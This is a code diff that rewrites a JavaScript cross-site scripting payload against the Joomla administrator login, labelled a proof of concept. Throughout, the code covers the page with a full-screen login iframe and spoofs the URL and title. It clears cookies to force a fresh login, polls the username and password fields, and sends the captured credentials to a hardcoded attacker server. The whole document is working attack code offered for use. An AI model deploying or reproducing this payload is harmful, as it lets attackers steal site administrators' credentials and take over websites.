@@ -1,26 +1,70 @@
-const exfilWebServer = 'http://192.168.5.5';  // !!! CHANGE THIS !!!
-const joomlaRoot = '';                        // !!! CHANGE THIS !!!
-const joomlaLoginURL = joomlaRoot + '/administrator/';
-const iframeID = 'ifr';
-const cmsID = '_joom_';
-let sniffedUsername = '';
-let sniffedPassword = '';
-let loginTitle = '';
-function getEndpointTitle(endpointURL) {
-  function decodeEntity(inStr) {
-    const textarea = document.createElement('textarea');
-    textarea.innerHTML = inStr;
-    return textarea.value;
+function displayLogMsg(inputLogMsg) {
+  function formatTime(inputTimeDigit, inputTotalDigits) {
+    return String(inputTimeDigit).padStart(inputTotalDigits, 0);
   }
-  const req = new XMLHttpRequest();
-  req.open('GET', endpointURL, false);
-  req.send(null);
-  return decodeEntity(req.responseText.match(/<title>(.*)<\/title>/)[1]);
+  let currentTime = new Date();
+  let currentTimeHr = formatTime(currentTime.getHours(), 2);
+  let currentTimeMin = formatTime(currentTime.getMinutes(), 2);
+  let currentTimeSec = formatTime(currentTime.getSeconds(), 2);
+  let currentTimeMsec = formatTime(currentTime.getMilliseconds(), 3);
+  console.log('[' + `${currentTimeHr}:${currentTimeMin}:${currentTimeSec}.${currentTimeMsec}` + '] ' + inputLogMsg);
 }
-function addIframeToCurrPage(iframeID, endpointURL, endpointTitle) {
+// STEP 1 - REMOVE UNREQUIRED HTML ELEMENTS FROM DOM (E.G. COOKIE CONSENT POPUP)
+async function checkDom() {
+  displayLogMsg('DOM ELEMENTS DELETED');
+  return;
+}
+// STEP 2 - PREPARE EXPLOITATION CONTEXT (E.G. (RE)CONFIGURE COOKIES)
+async function startPoc() {
+  displayLogMsg('STARTING POC');
+  // CLEAR COOKIE JAR - DISCONNECTS VICTIM USER FROM WEB APPLICATION (IF AUTHENTICATED; CLIENT-SIDE ONLY)
+  cookieJarOverflow();
+  return;
+}
+function cookieJarOverflow() {
+  const cookieJarLimit = 400;   // ADJUST, IF REQUIRED
+  let cookiePostfixValid = '=a;';
+  const cookiePostfixInvalid = '=a; expires=Thu, 01 Jan 1970 00:00:01 GMT;';
+  if (location.protocol == 'https:') {
+    cookiePostfixValid += ' Secure';
+  }
+  function fillCookieJar(inputCookieJarLimit, inputCookiePostfix) {
+    for(let index=0; index<inputCookieJarLimit; index++) {
+      document.cookie = 'cookie' + index + inputCookiePostfix;
+    }
+  }
+  fillCookieJar(cookieJarLimit, cookiePostfixValid);
+  fillCookieJar(cookieJarLimit, cookiePostfixInvalid);
+  displayLogMsg('COOKIE JAR EMPTIED => GAINED UNAUTHENTICATED CONTEXT');
+}
+// STEP 3 - EXECUTE PAYLOAD (HIGH-LEVEL OVERVIEW)
+async function executePayload() {
+  // GET LOGIN PAGE TITLE
+  getUriTitle(joomlaUriPathLogin)
+    .then(result => {
+      joomlaUriLoginTitle = result;
+      displayLogMsg('Login title: ' + joomlaUriLoginTitle);
+    })
+    .then(result => {
+      // SET WINDOW ADDRESS BAR TO LOGIN PAGE URI
+      window.history.replaceState(null, null, joomlaUriLogin);
+      displayLogMsg('SET WINDOW ADDRESS BAR TO LOGIN PAGE URI');
+      // SET WINDOW TITLE TO LOGIN PAGE TITLE
+      window.top.document.title = joomlaUriLoginTitle;
+      displayLogMsg('SET WINDOW TITLE TO LOGIN PAGE TITLE');
+      // LOAD LOGIN PAGE IN FULL SCREEN IFRAME
+      addIframeToCurrPage();
+    });
+}
+async function getUriTitle(inputUri) {
+  return await fetch(inputUri)
+    .then(response => response.text())
+    .then(body => new DOMParser().parseFromString(body, 'text/html').title);
+}
+function addIframeToCurrPage() {
   const ifr = document.createElement('iframe');
-  ifr.id = iframeID;
-  ifr.setAttribute('src', endpointURL);
+  ifr.id = ifrId;
+  ifr.setAttribute('src', joomlaUriLogin);
   ifr.style.position = 'fixed';
   ifr.style.left = '0px';
   ifr.style.top = '0px';
@@ -28,29 +72,117 @@ function addIframeToCurrPage(iframeID, endpointURL, endpointTitle) {
   ifr.style.height = '100%';
   ifr.style.border = '0';
   document.body.appendChild(ifr);
-  window.top.document.title = endpointTitle;
-}
-function monitorJoomlaUserInput(iframeID, endpointTitle) {
-  const endpointURL = document.getElementById(iframeID).contentDocument.location.pathname;
-  window.history.replaceState(null, endpointTitle, endpointURL);
-  let inputTags, i;
-  inputTags = document.getElementById(iframeID).contentDocument.getElementsByTagName('input');
-  for (i = 0; i < inputTags.length; i ++) {
-    if ((inputTags[i].id == 'mod-login-username') && (sniffedUsername != inputTags[i].value)) {
-      sniffedUsername = inputTags[i].value;
+  displayLogMsg('CURRENT PAGE LAID OVER WITH LOGIN PAGE VIA IFRAME');
+  // ADD EVENTLISTENER
+  //   TRIGGER ONCE IFRAME FULLY LOADED
+  ifr.addEventListener('load', () => {
+    // [CASE] IFRAME DOCUMENT EXISTS
+    if (ifr.contentDocument) {
+      const iframeCurrentUri = ifr.contentWindow.location.href;
+      // SET PARENT WINDOW ADDRESS BAR TO CURRENT URI OF IFRAME
+      window.history.replaceState(null, null, iframeCurrentUri);
+      displayLogMsg('IFRAME LOADED - URI: ' + iframeCurrentUri);
+      // SET PARENT WINDOW TITLE TO CURRENT TITLE OF IFRAME
+      getUriTitle(iframeCurrentUri)
+        .then(result => {
+          window.top.document.title = result;
+          displayLogMsg('IFRAME LOADED - TITLE: ' + result);
+        });
+      // [CASE] INTERVAL MONITOR EXISTS
+      if (intervalMonitor) {
+        // STOP INTERVAL FROM REPEATING
+        clearInterval(intervalMonitor);
+        displayLogMsg('STOPPED TO MONITOR USER ACTIVITY - UNAUTHENTICATED/AUTHENTICATED');
+      }
+      // [CASE] USER IS NOT LOGGED IN
+      if (!isUserLoggedIn) {
+        // [CASE] CURRENT URI OF IFRAME IS LOGIN PAGE
+        if (iframeCurrentUri == joomlaUriLogin) {
+          displayLogMsg('USER IS NOT LOGGED IN AND CURRENT URI OF IFRAME IS LOGIN PAGE');
+          // KEEP MONITORING USER LOGIN INPUT ACTIVITY
+          displayLogMsg('STARTING TO MONITOR USER ACTIVITY - UNAUTHENTICATED');
+          intervalMonitor = setInterval(() => {
+            // GET HTML CONTENT OF IFRAME
+            let ifrHtml = document.getElementById(ifrId).contentDocument;
+            // [CASE] HTML OF IFRAME EXISTS (I.E. PAGE SUCCESSFULLY LOADED IN WEB BROWSER WITHIN IFRAME)
+            if (ifrHtml) {
+              getLoginCreds(ifrHtml);
+            }
+            // CHECK IF USER CAN ACCESS MANAGE USERS PAGE
+            canUserAccessManageUsersPage().then(result => {
+              // [CASE] USER IS NOT LOGGED IN AND USER CAN ACCESS MANAGE USERS PAGE (I.E. USER JUST SUCCESSFULLY LOGGED IN)
+              if ((!isUserLoggedIn) && (result)) {
+                // SET USER STATUS TO LOGGED IN
+                isUserLoggedIn = true;
+                displayLogMsg('USER SUCCESSFULLY LOGGED IN');
+                // EXFILTRATE CREDENTIALS
+                exfilCreds();
+              }
+            });
+          }, 100);
+        }
+      }
+      // [CASE] USER IS LOGGED IN
+      else {
+        displayLogMsg('USER IS LOGGED IN');
+        // KEEP MONITORING USER LOGOUT ACTIVITY
+        displayLogMsg('STARTING TO MONITOR USER ACTIVITY - AUTHENTICATED');
+        intervalMonitor = setInterval(() => {
+          // CHECK IF USER CAN ACCESS MANAGE USERS PAGE
+          canUserAccessManageUsersPage().then(result => {
+            // [CASE] USER IS LOGGED IN AND USER CAN NOT ACCESS MANAGE USERS PAGE (I.E. USER JUST SUCCESSFULLY LOGGED OUT)
+            if ((isUserLoggedIn) && (!result)) {
+              // SET USER STATUS TO LOGGED OUT
+              isUserLoggedIn = false;
+              displayLogMsg('USER SUCCESSFULLY LOGGED OUT');
+            }
+          });
+        }, 100);
+      }
     }
-    if ((inputTags[i].id == 'mod-login-password') && (sniffedPassword != inputTags[i].value)) {
-      sniffedPassword = inputTags[i].value;
-    }
-  }
-  const ifr = document.getElementById(iframeID);
-  ifr.contentDocument.body.addEventListener('submit', exfilCreds);
-  function exfilCreds() {
-    const exfilImage = new Image();
-    exfilImage.onload = function() { image.src = this.src; };
-    exfilImage.src = exfilWebServer + '/images/' + encodeURIComponent(btoa(location.host + cmsID + sniffedUsername + ':' + sniffedPassword)) + '.jpg';
-  }
+  });
 }
-loginTitle = getEndpointTitle(joomlaLoginURL);
-addIframeToCurrPage(iframeID, joomlaLoginURL, loginTitle);
-setInterval(function() { monitorJoomlaUserInput(iframeID, loginTitle); }, 150);
+async function canUserAccessManageUsersPage() {
+  return await fetch(joomlaUriPathManageUsers)
+    .then(response => response.text().then(body => {
+      const bodyHtml = new DOMParser().parseFromString(body, 'text/html');
+      // USER IS AUTHENTICATED IF FOLLOWING STATEMENTS ARE TRUE REGARDING RESPONSE TO MANAGE USERS ENDPOINT:
+      //   RESPONSE STATUS IS EQUAL TO 200
+      //   RESPONSE HTML DOES CONTAIN STRING 'Users'
+      //   RESPONSE HTML DOES NOT CONTAIN STRING 'Log in'
+      return ((response.status == 200) && (bodyHtml.body.textContent.includes('Users')) && (!bodyHtml.body.textContent.includes('Log in')));
+    }));
+}
+async function getLoginCreds(inputIfrHtml) {
+  // GET STOLEN USERNAME
+  stolenUsername = inputIfrHtml.getElementById(usernameElementId).value;
+  // GET STOLEN PASSWORD
+  stolenPassword = inputIfrHtml.getElementById(passwordElementId).value;
+  return;
+}
+async function exfilCreds() {
+  await getUri(attVpsExfilCreds + '?user=' + encodeURIComponent(btoa(stolenUsername)) + '&pass=' + encodeURIComponent(btoa(stolenPassword)));
+  displayLogMsg('EXFILTRATING CREDS: ' + stolenUsername + ':' + stolenPassword);
+}
+async function getUri(inputUri) {
+  return await fetch(inputUri, {mode: 'no-cors'});
+}
+// HARDCODED VALUES
+const attVpsExfilCreds = 'http://192.168.8.24/exfil';   // !!! CHANGE THIS !!!
+const joomlaUriPathWebRoot = '/';                    // !!! CHANGE THIS !!!
+const joomlaUriPathLogin = joomlaUriPathWebRoot + 'administrator/index.php';
+const joomlaUriPathManageUsers = joomlaUriPathWebRoot + 'administrator/index.php?option=com_users&view=users';
+const joomlaUriLogin = window.location.protocol + '//' + window.location.hostname + joomlaUriPathLogin;
+let joomlaUriLoginTitle = '';
+const ifrId = 'loginifr';
+let usernameElementId = 'mod-login-username';
+let passwordElementId = 'mod-login-password';
+let stolenUsername = '';
+let stolenPassword = '';
+let isUserLoggedIn = false;
+let intervalMonitor = null;
+// START
+checkDom()
+  .then(result => startPoc())
+  .then(result => executePayload());
+// EoF
